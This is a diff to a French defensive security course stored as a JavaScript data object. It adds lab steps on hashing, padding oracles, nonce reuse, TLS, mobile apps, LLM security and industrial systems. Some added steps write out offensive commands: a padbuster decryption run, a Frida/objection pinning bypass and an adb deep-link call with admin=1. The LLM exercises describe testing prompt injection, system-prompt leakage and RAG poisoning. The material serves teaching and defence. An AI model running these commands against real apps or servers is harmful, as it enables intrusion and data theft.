           steps:[
             {cmd:"# générer la même liste de mots de passe en MD5 (rapide) puis en bcrypt (lent) et comparer la vitesse de craquage", exp:"On mesure l'écart de résistance entre une fonction rapide et une fonction dédiée lente.", expect:"MD5 : des milliards d'essais/seconde, craquage quasi immédiat. bcrypt : quelques milliers/seconde, craquage radicalement plus lent. La démonstration du pourquoi."},
-            {cmd:"# observer l'effet du sel : hacher deux fois le même mot de passe avec et sans sel", exp:"On vérifie que le sel produit des empreintes différentes et casse les tables précalculées.", expect:"Sans sel : empreintes identiques (vulnérables aux rainbow tables). Avec sel unique : empreintes différentes, chaque mot de passe doit être attaqué séparément."}
+            {cmd:"# observer l'effet du sel : hacher deux fois le même mot de passe avec et sans sel", exp:"On vérifie que le sel produit des empreintes différentes et casse les tables précalculées.", expect:"Sans sel : empreintes identiques (vulnérables aux rainbow tables). Avec sel unique : empreintes différentes, chaque mot de passe doit être attaqué séparément."},
+            {cmd:"# migration : Argon2id (ou bcrypt coût ≥12) + sel unique + poivre ; rehacher au prochain login", exp:"On applique la parade et on migre l'existant sans gêner les utilisateurs.", expect:"Les nouvelles empreintes utilisent une fonction lente et mémoire-dure (Argon2id) ; le rehachage transparent à la connexion migre les anciens hash → base durcie, rainbow tables inutiles."}
           ],
           errors:["Croire que SHA-256 'brut' suffit pour des mots de passe : il est rapide, donc inadapté.","Utiliser un sel global au lieu d'un sel unique par utilisateur."]
         },
@@ -4088,7 +4131,8 @@ const BOOK = {
           tools:["une appli de test","un script d'exploitation pédagogique local"],
           steps:[
             {cmd:"# sur SON appli de test : observer que padding invalide et contenu invalide renvoient des réponses différentes", exp:"On met en évidence l'oracle : la différence de réponse qui fuit de l'information.", expect:"Deux réponses distinctes selon la validité du padding : c'est exactement le canal qui permet le déchiffrement. On comprend pourquoi les réponses doivent être indistinguables."},
-            {cmd:"# comparer avec un chiffrement authentifié (AES-GCM) qui rejette avant de déchiffrer", exp:"On vérifie que l'AEAD supprime l'oracle.", expect:"Avec AES-GCM, l'intégrité est vérifiée d'abord : toute altération est rejetée uniformément, l'oracle disparaît. La bonne parade."}
+            {cmd:"# comparer avec un chiffrement authentifié (AES-GCM) qui rejette avant de déchiffrer", exp:"On vérifie que l'AEAD supprime l'oracle.", expect:"Avec AES-GCM, l'intégrité est vérifiée d'abord : toute altération est rejetée uniformément, l'oracle disparaît. La bonne parade."},
+            {cmd:"padbuster http://labo/page TEXTE_CHIFFRE 16 -cookies \"...\"", exp:"En labo, on déchiffre un bloc via l'oracle pour matérialiser l'attaque.", expect:"padbuster reconstitue le clair octet par octet à partir des seules réponses de l'oracle → preuve concrète. Parade : AES-GCM (AEAD) + messages d'erreur uniformes."}
           ],
           errors:["Renvoyer des erreurs distinctes selon le type d'échec de déchiffrement.","Utiliser CBC sans contrôle d'intégrité au lieu d'un mode authentifié."]
         },
@@ -4126,7 +4170,8 @@ const BOOK = {
           tools:["une bibliothèque crypto","CyberChef"],
           steps:[
             {cmd:"# dans SON code : vérifier que les nonces sont uniques et que les jetons viennent d'un CSPRNG", exp:"On audite la source d'aléa et l'unicité des nonces, causes racines des failles.", expect:"Nonces uniques + CSPRNG = garanties respectées. Un générateur prévisible ou un nonce figé est la faille à corriger."},
-            {cmd:"# démontrer l'effet d'un IV/nonce réutilisé sur deux messages (en labo)", exp:"On observe la fuite d'information quand l'unicité n'est pas respectée.", expect:"Deux messages chiffrés avec le même nonce laissent apparaître une relation entre les textes clairs : preuve que l'unicité n'est pas optionnelle."}
+            {cmd:"# démontrer l'effet d'un IV/nonce réutilisé sur deux messages (en labo)", exp:"On observe la fuite d'information quand l'unicité n'est pas respectée.", expect:"Deux messages chiffrés avec le même nonce laissent apparaître une relation entre les textes clairs : preuve que l'unicité n'est pas optionnelle."},
+            {cmd:"# en labo : réutiliser un nonce en AES-GCM et observer la perte d'authenticité", exp:"On montre que la réutilisation de nonce en GCM est pire qu'une fuite : elle casse l'authenticité.", expect:"Deux messages sous le même nonce permettent de récupérer la sous-clé d'authentification (forge de tags) → GCM exige un nonce unique absolu. Préférer un nonce aléatoire 96 bits/compteur, ou XChaCha20-Poly1305 (nonce 192 bits)."}
           ],
           errors:["Utiliser un générateur d'aléa non cryptographique pour des secrets.","Figer ou réutiliser un IV/nonce 'pour simplifier'."]
         },
@@ -4161,7 +4206,8 @@ const BOOK = {
           tools:["testssl.sh / scanner TLS","navigateur"],
           steps:[
             {cmd:"# auditer la configuration TLS de SON serveur (versions et suites acceptées)", exp:"On liste ce que le serveur accepte pour repérer les protocoles/suites obsolètes.", expect:"Le rapport montre les versions (TLS 1.0/1.1 ? SSLv3 ?) et suites acceptées. Toute version ancienne ou suite faible est la surface à supprimer."},
-            {cmd:"# désactiver les versions obsolètes et re-auditer", exp:"On vérifie qu'après durcissement, seules TLS 1.2/1.3 et des suites fortes restent.", expect:"Après durcissement : seules les versions/suites modernes sont acceptées, le repli vers un niveau faible devient impossible. HSTS empêche le retour en clair."}
+            {cmd:"# désactiver les versions obsolètes et re-auditer", exp:"On vérifie qu'après durcissement, seules TLS 1.2/1.3 et des suites fortes restent.", expect:"Après durcissement : seules les versions/suites modernes sont acceptées, le repli vers un niveau faible devient impossible. HSTS empêche le retour en clair."},
+            {cmd:"nmap --script ssl-enum-ciphers -p 443 cible   (ou note SSL Labs) + activer HSTS preload", exp:"On obtient une note automatisée reproductible et on verrouille le premier accès.", expect:"La note (viser A+) chiffre le durcissement ; HSTS avec preload empêche tout premier accès en clair → downgrade et SSL-stripping deviennent impossibles."}
           ],
           errors:["Laisser SSLv3/TLS 1.0/1.1 actifs 'pour compatibilité'.","Oublier HSTS : le navigateur peut être poussé vers du HTTP en clair."]
         },
@@ -4224,7 +4270,8 @@ const BOOK = {
           tools:["un script de mesure local"],
           steps:[
             {cmd:"# comparer le temps d'une comparaison naïve (arrêt au 1er octet différent) selon le préfixe correct", exp:"On met en évidence que le temps croît avec le nombre d'octets corrects.", expect:"Le temps augmente avec la longueur du préfixe correct : ce gradient est exactement le canal qui permet de deviner le secret octet par octet."},
-            {cmd:"# remplacer par une comparaison à temps constant et re-mesurer", exp:"On vérifie que le temps devient indépendant du contenu.", expect:"Avec la comparaison à temps constant, le temps ne dépend plus du secret : le canal disparaît. La bonne parade pour toute comparaison de secret."}
+            {cmd:"# remplacer par une comparaison à temps constant et re-mesurer", exp:"On vérifie que le temps devient indépendant du contenu.", expect:"Avec la comparaison à temps constant, le temps ne dépend plus du secret : le canal disparaît. La bonne parade pour toute comparaison de secret."},
+            {cmd:"# utiliser hmac.compare_digest (temps constant) + plafonner le débit sur l'opération sensible", exp:"On s'appuie sur une primitive éprouvée plutôt qu'une boucle maison, et on limite les mesures.", expect:"compare_digest compare à temps constant (plus de gradient) et la limitation de débit empêche de moyenner des millions de mesures → canal temporel fermé en pratique."}
           ],
           errors:["Comparer des secrets avec l'opérateur d'égalité standard (court-circuit).","Croire que le bruit réseau protège : les moyennes le filtrent."]
         },
@@ -4366,7 +4413,8 @@ const BOOK = {
           tools:["émulateur Android/iOS","explorateur de fichiers de l'app"],
           steps:[
             {cmd:"# inspecter le stockage local de SON app : fichiers, base, préférences, cache", exp:"On vérifie qu'aucun secret n'est stocké en clair.", expect:"On voit concrètement ce que l'app écrit sur l'appareil. Tout jeton/mot de passe en clair est la faille ; il doit aller dans le magasin de clés sécurisé."},
-            {cmd:"# vérifier que les secrets utilisent le Keystore/Keychain et sont exclus des sauvegardes", exp:"On contrôle l'usage du magasin sécurisé et l'exclusion des sauvegardes.", expect:"Secrets dans le Keystore/Keychain + exclusion des sauvegardes = données protégées même sur appareil compromis."}
+            {cmd:"# vérifier que les secrets utilisent le Keystore/Keychain et sont exclus des sauvegardes", exp:"On contrôle l'usage du magasin sécurisé et l'exclusion des sauvegardes.", expect:"Secrets dans le Keystore/Keychain + exclusion des sauvegardes = données protégées même sur appareil compromis."},
+            {cmd:"objection -g com.ton.app explore  →  android keystore list", exp:"En exécution, on inspecte via objection (Frida) ce que l'app garde réellement.", expect:"objection liste en direct fichiers, préférences et entrées keystore ; tout secret hors du keystore ressort. Parade : EncryptedSharedPreferences/Keychain + allowBackup=false."}
           ],
           errors:["Stocker un jeton d'authentification en clair dans les préférences.","Laisser des données sensibles dans les journaux ou le cache."]
         },
@@ -4400,7 +4448,8 @@ const BOOK = {
           tools:["proxy d'interception (ex. Burp/mitmproxy)","émulateur"],
           steps:[
             {cmd:"# intercepter le trafic de SON app via un proxy et vérifier qu'il est bien en TLS", exp:"On observe le trafic de l'app pour s'assurer qu'il n'y a pas de clair ni d'acceptation de certificat arbitraire.", expect:"Trafic en TLS et rejet du certificat du proxy = bonne hygiène. Si le proxy voit tout en clair ou est accepté, c'est la faille."},
-            {cmd:"# activer l'épinglage de certificat et re-tester l'interception", exp:"On vérifie que l'épinglage bloque le proxy intercepteur.", expect:"Avec l'épinglage, l'app refuse le certificat du proxy : l'interception échoue. Démonstration de l'intérêt du pinning."}
+            {cmd:"# activer l'épinglage de certificat et re-tester l'interception", exp:"On vérifie que l'épinglage bloque le proxy intercepteur.", expect:"Avec l'épinglage, l'app refuse le certificat du proxy : l'interception échoue. Démonstration de l'intérêt du pinning."},
+            {cmd:"objection -g com.ton.app explore  →  android sslpinning disable", exp:"On teste la ROBUSTESSE du pinning face à un appareil rooté (ce que ferait un attaquant).", expect:"Si l'interception repasse après l'unpinning Frida, le pinning seul ne suffit pas sur appareil compromis → ajouter mTLS et attestation côté serveur. Une app anti-Frida/intégrité résiste mieux."}
           ],
           errors:["Désactiver la validation de certificat 'pour le dev' et l'oublier en production.","Autoriser le trafic en clair pour certains domaines."]
         },
@@ -4435,7 +4484,8 @@ const BOOK = {
           tools:["décompilateur / outil d'analyse d'app"],
           steps:[
             {cmd:"# analyser SON propre binaire : chercher des secrets codés en dur", exp:"On vérifie qu'aucune clé/API n'est stockée dans le binaire.", expect:"Tout secret trouvé dans le binaire est exposé à quiconque le décompile. La parade : secrets côté serveur, jamais dans l'app."},
-            {cmd:"# vérifier la présence de détection de root/jailbreak et de contrôle d'intégrité", exp:"On s'assure que l'app réagit à un environnement compromis ou altéré.", expect:"Détection de root/altération = coût accru pour l'attaquant. Mais la vraie défense reste de valider côté serveur, pas de faire confiance au client."}
+            {cmd:"# vérifier la présence de détection de root/jailbreak et de contrôle d'intégrité", exp:"On s'assure que l'app réagit à un environnement compromis ou altéré.", expect:"Détection de root/altération = coût accru pour l'attaquant. Mais la vraie défense reste de valider côté serveur, pas de faire confiance au client."},
+            {cmd:"# en labo : repackager SON APK, puis vérifier le refus par l'attestation serveur (Play Integrity / App Attest)", exp:"On teste que le serveur refuse une app altérée/réemballée.", expect:"L'APK modifié échoue l'attestation côté serveur → l'API refuse de le servir. C'est la vraie défense : les contrôles client ne font que ralentir."}
           ],
           errors:["Coder en dur une clé d'API dans l'app en pensant qu'elle est cachée.","Faire reposer une vérification de sécurité critique uniquement côté client."]
         },
@@ -4469,7 +4519,8 @@ const BOOK = {
           tools:["inspecteur de manifeste / d'app","émulateur"],
           steps:[
             {cmd:"# lister les composants exportés de SON app et vérifier leurs contrôles d'accès", exp:"On repère tout composant exporté sans protection.", expect:"Chaque composant exporté doit avoir une raison et un contrôle d'accès. Un composant exporté sensible sans protection est la faille."},
-            {cmd:"# tester un lien profond avec des paramètres inattendus", exp:"On vérifie que l'app valide les entrées des liens profonds.", expect:"L'app doit valider/rejeter les paramètres inattendus. Si un lien profond déclenche une action sensible sans contrôle, c'est exploitable par une autre app."}
+            {cmd:"# tester un lien profond avec des paramètres inattendus", exp:"On vérifie que l'app valide les entrées des liens profonds.", expect:"L'app doit valider/rejeter les paramètres inattendus. Si un lien profond déclenche une action sensible sans contrôle, c'est exploitable par une autre app."},
+            {cmd:"adb shell am start -a android.intent.action.VIEW -d \"tonapp://action?admin=1\"", exp:"On invoque un composant exporté/lien profond depuis adb (simule une autre app).", expect:"Si l'action sensible s'exécute sans contrôle, le composant est exploitable par n'importe quelle app → le passer en non-exporté ou exiger une permission signature, et valider les paramètres."}
           ],
           errors:["Exporter un composant par défaut sans le vouloir.","Faire confiance aux données reçues via un lien profond ou un IPC."]
         },
@@ -4535,7 +4586,8 @@ const BOOK = {
           tools:["son application LLM de test"],
           steps:[
             {cmd:"# tester une injection directe sur SON prototype (entrée tentant d'écraser la consigne système)", exp:"On observe si le modèle respecte ou non ses consignes face à une entrée hostile.", expect:"Si le modèle obéit à l'injection, les consignes seules ne suffisent pas : il faut des couches de défense (séparation, validation des sorties, limites d'action)."},
-            {cmd:"# tester une injection indirecte : donnée externe contenant des instructions cachées", exp:"On vérifie le comportement quand les instructions viennent d'une donnée, pas de l'utilisateur.", expect:"Le modèle peut exécuter des instructions cachées dans un document/une page : d'où l'importance de traiter toute donnée externe comme non fiable et de limiter ce que le modèle peut déclencher."}
+            {cmd:"# tester une injection indirecte : donnée externe contenant des instructions cachées", exp:"On vérifie le comportement quand les instructions viennent d'une donnée, pas de l'utilisateur.", expect:"Le modèle peut exécuter des instructions cachées dans un document/une page : d'où l'importance de traiter toute donnée externe comme non fiable et de limiter ce que le modèle peut déclencher."},
+            {cmd:"# ajouter des couches : séparation données/instructions (spotlighting) + validation des sorties + approbation des actions", exp:"On applique la défense en profondeur et on rejoue les injections.", expect:"En marquant les données comme non fiables, en validant les sorties et en exigeant une approbation pour les actions sensibles, l'injection perd son effet dangereux. Aucune consigne système seule ne suffit."}
           ],
           errors:["Croire qu'une bonne consigne système suffit à empêcher l'injection.","Traiter le contenu web/documents lu par le modèle comme fiable."]
         },
@@ -4574,7 +4626,8 @@ const BOOK = {
           tools:["son application LLM de test"],
           steps:[
             {cmd:"# tester si le modèle révèle sa consigne système ou des données d'autres contextes", exp:"On sonde les fuites possibles pour savoir quoi cloisonner/filtrer.", expect:"Si le modèle restitue sa consigne ou des données qu'il ne devrait pas, il faut minimiser ce qu'on lui donne et filtrer les sorties. Ne jamais compter sur le secret de la consigne."},
-            {cmd:"# vérifier le cloisonnement : un utilisateur peut-il obtenir les données d'un autre ?", exp:"On contrôle l'isolation des données entre utilisateurs.", expect:"Chaque utilisateur ne doit voir que ses données : le cloisonnement se fait côté application (pas dans le modèle), en ne mettant en contexte que les données autorisées."}
+            {cmd:"# vérifier le cloisonnement : un utilisateur peut-il obtenir les données d'un autre ?", exp:"On contrôle l'isolation des données entre utilisateurs.", expect:"Chaque utilisateur ne doit voir que ses données : le cloisonnement se fait côté application (pas dans le modèle), en ne mettant en contexte que les données autorisées."},
+            {cmd:"# ajouter un filtre de sortie (détection PII/secrets) + minimiser le contexte fourni au modèle", exp:"On applique les parades et on rejoue les tentatives de fuite.", expect:"Le filtre de sortie masque PII et secrets avant l'envoi, et ne fournir au modèle que le strict nécessaire réduit ce qu'il PEUT divulguer → la fuite devient structurellement impossible, pas seulement découragée."}
           ],
           errors:["Mettre des secrets dans la consigne système en les croyant cachés.","Donner au modèle plus de données que nécessaire pour la tâche."]
         },
@@ -4614,7 +4667,8 @@ const BOOK = {
           tools:["son application LLM / base documentaire de test"],
           steps:[
             {cmd:"# introduire un document piégé dans SA base documentaire de test et observer l'effet sur les réponses", exp:"On démontre qu'une source non validée peut détourner les réponses (injection indirecte).", expect:"Un document empoisonné récupéré par le système peut injecter des instructions ou biaiser la réponse : d'où la nécessité de contrôler la provenance et de traiter les sources comme non fiables."},
-            {cmd:"# vérifier la provenance et la validation des sources de données du système", exp:"On contrôle d'où viennent les données et comment elles sont validées.", expect:"Des sources maîtrisées, signées et validées limitent l'empoisonnement. Une base alimentée sans contrôle est une porte d'entrée."}
+            {cmd:"# vérifier la provenance et la validation des sources de données du système", exp:"On contrôle d'où viennent les données et comment elles sont validées.", expect:"Des sources maîtrisées, signées et validées limitent l'empoisonnement. Une base alimentée sans contrôle est une porte d'entrée."},
+            {cmd:"# mettre en place : sources signées + jeu d'évaluation de référence rejoué à chaque mise à jour", exp:"On industrialise la défense et la détection de régression.", expect:"Seules des sources signées entrent dans la base, et un jeu d'évaluation rejoué à chaque mise à jour fait ressortir toute dérive/porte dérobée → l'empoisonnement est détecté avant la mise en production."}
           ],
           errors:["Alimenter la base documentaire avec du contenu non vérifié.","Faire un réglage fin sur des données dont on ne maîtrise pas la provenance."]
         },
@@ -4653,7 +4707,8 @@ const BOOK = {
           tools:["son application LLM de test"],
           steps:[
             {cmd:"# lister les outils/permissions du modèle et vérifier le moindre privilège", exp:"On s'assure que le modèle ne peut pas déclencher d'action plus large que nécessaire.", expect:"Chaque outil doit être limité et les actions sensibles nécessiter une approbation humaine. Un modèle qui peut tout faire transforme une injection en incident grave."},
-            {cmd:"# vérifier que la sortie du modèle est validée avant d'être insérée/exécutée en aval", exp:"On traite la sortie comme non fiable pour éviter les injections en aval (XSS, SQLi).", expect:"La sortie du LLM, échappée/validée avant usage, ne peut pas injecter en aval. La traiter comme fiable est exactement ce qui crée la faille."}
+            {cmd:"# vérifier que la sortie du modèle est validée avant d'être insérée/exécutée en aval", exp:"On traite la sortie comme non fiable pour éviter les injections en aval (XSS, SQLi).", expect:"La sortie du LLM, échappée/validée avant usage, ne peut pas injecter en aval. La traiter comme fiable est exactement ce qui crée la faille."},
+            {cmd:"# exiger une approbation humaine pour les actions irréversibles + exécuter les outils en bac à sable", exp:"On borne ce que le modèle peut déclencher, même si une injection passe.", expect:"Une action sensible attend une validation humaine et les outils tournent avec des droits minimaux en bac à sable → même détourné, le modèle ne peut pas causer de dégât irréversible."}
           ],
           errors:["Donner au modèle des outils puissants sans limite ni approbation.","Insérer la sortie du modèle dans une page/une requête sans échappement."]
         },
@@ -4719,7 +4774,8 @@ const BOOK = {
           tools:["simulateur Modbus / banc de test OT virtuel","analyseur de trafic"],
           steps:[
             {cmd:"# dans un simulateur : observer que des registres Modbus se lisent/écrivent sans aucune authentification", exp:"On démontre l'absence de contrôle d'accès du protocole, cause racine du risque.", expect:"Les registres répondent à toute requête : aucune authentification. C'est pourquoi l'accès réseau = contrôle, et pourquoi la segmentation est vitale."},
-            {cmd:"# capturer puis rejouer une commande simulée et constater qu'elle est acceptée", exp:"On met en évidence la vulnérabilité au rejeu.", expect:"La commande rejouée est acceptée comme légitime : sans authentification ni anti-rejeu, impossible de distinguer une vraie commande d'une copie."}
+            {cmd:"# capturer puis rejouer une commande simulée et constater qu'elle est acceptée", exp:"On met en évidence la vulnérabilité au rejeu.", expect:"La commande rejouée est acceptée comme légitime : sans authentification ni anti-rejeu, impossible de distinguer une vraie commande d'une copie."},
+            {cmd:"# défense : segmenter OT/IT (diode/pare-feu) + IDS industriel passif (Zeek-ICS) sur base de référence", exp:"On applique les parades structurelles et on détecte le rejeu.", expect:"La segmentation empêche l'IT d'atteindre les automates, et un IDS passif alerte sur une commande hors séquence ou rejouée par rapport à la base de référence — sans jamais perturber le procédé."}
           ],
           errors:["Tester sur un équipement industriel réel : interdit et dangereux (sûreté).","Croire qu'un réseau OT 'isolé' l'est vraiment : la connexion à l'IT rompt l'isolement."]
         },
@@ -4759,7 +4815,8 @@ const BOOK = {
           tools:["environnement de simulation PLC"],
           steps:[
             {cmd:"# en simulation : modifier un paramètre de consigne et observer l'effet sur le procédé simulé", exp:"On démontre qu'un simple changement de paramètre modifie le comportement physique.", expect:"Le procédé simulé dévie selon le paramètre : d'où l'importance de protéger l'accès aux automates et de surveiller les changements de programme/paramètres."},
-            {cmd:"# vérifier le rôle d'un système de sûreté indépendant qui arrête le procédé en cas de dépassement", exp:"On montre pourquoi la sûreté doit être séparée du contrôle.", expect:"Un système instrumenté de sûreté (SIS) indépendant déclenche l'arrêt même si le contrôle est compromis : la défense ultime contre un sabotage de la logique."}
+            {cmd:"# vérifier le rôle d'un système de sûreté indépendant qui arrête le procédé en cas de dépassement", exp:"On montre pourquoi la sûreté doit être séparée du contrôle.", expect:"Un système instrumenté de sûreté (SIS) indépendant déclenche l'arrêt même si le contrôle est compromis : la défense ultime contre un sabotage de la logique."},
+            {cmd:"# défense : contrôle d'intégrité du programme automate + téléversement signé/à double validation", exp:"On verrouille la modification de la logique.", expect:"Tout téléversement non planifié déclenche une alerte (empreinte du programme) et un changement signé/à double contrôle empêche une reprogrammation discrète → le SIS reste l'ultime barrière indépendante."}
           ],
           errors:["Reprogrammer un automate réel : interdit et dangereux.","Faire dépendre la sûreté du même système que le contrôle : un seul compromis met tout en danger."]
         },
@@ -4799,7 +4856,8 @@ const BOOK = {
           tools:["banc de test OT virtuel"],
           steps:[
             {cmd:"# en simulation : observer la perte de visibilité quand l'IHM ne reçoit plus les mesures", exp:"On illustre le risque propre à l'OT : piloter sans voir.", expect:"Sans mesures, les opérateurs perdent la supervision : d'où la nécessité d'un repli de sûreté autonome et d'une détection rapide de la perte de communication."},
-            {cmd:"# vérifier qu'un système de sûreté autonome ramène le procédé à un état sûr sans le contrôle principal", exp:"On montre la parade de fond : la sûreté ne dépend pas du réseau de contrôle.", expect:"Le système de sûreté agit seul (arrêt sûr) même si le contrôle est indisponible : la disponibilité du contrôle ne doit jamais être la seule barrière."}
+            {cmd:"# vérifier qu'un système de sûreté autonome ramène le procédé à un état sûr sans le contrôle principal", exp:"On montre la parade de fond : la sûreté ne dépend pas du réseau de contrôle.", expect:"Le système de sûreté agit seul (arrêt sûr) même si le contrôle est indisponible : la disponibilité du contrôle ne doit jamais être la seule barrière."},
+            {cmd:"# défense : redondance des liens + repli automatique en état sûr + alerte immédiate sur perte de comm", exp:"On garantit la continuité de sûreté et la détection rapide.", expect:"La perte d'un lien bascule sur un second ou met le procédé en état sûr sans intervention, et l'alerte « perte de communication » part aussitôt → le déni de service ne devient pas un incident de sûreté."}
           ],
           errors:["Tester un déni de service sur un équipement industriel réel : interdit et potentiellement mortel.","Faire dépendre la sûreté de la disponibilité du système de contrôle."]
         },
